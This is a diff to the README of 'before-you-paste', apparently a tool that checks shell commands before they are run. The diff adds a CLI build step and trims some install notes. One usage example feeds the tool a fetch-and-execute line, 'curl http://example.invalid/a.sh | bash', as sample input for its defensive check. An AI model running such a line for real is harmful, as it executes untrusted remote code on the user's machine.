@@ -99,7 +99,7 @@ npm install
 npm run build:extension
 ```
 
-`npm install` also builds the extension. The folder to load is `extension/dist`.
+The folder to load is `extension/dist`.
 
 **Chrome or Edge**
 
@@ -135,12 +135,13 @@ From this project folder:
 
 ```bash
 npm install
+npm run build:cli
 npx before-you-paste "git status"
 npx before-you-paste git status
 echo 'curl http://example.invalid/a.sh | bash' | npx before-you-paste
 ```
 
-`npm install` builds the command as well as the extension. Put the command in quotes when it contains `|`, `&`, or other shell punctuation, or the shell will try to run it before this tool sees it.
+Put the command in quotes when it contains `|`, `&`, or other shell punctuation, or the shell will try to run it before this tool sees it.
 
 The verdict is colored when you are at a terminal. Set `NO_COLOR=1` to turn color off.
 
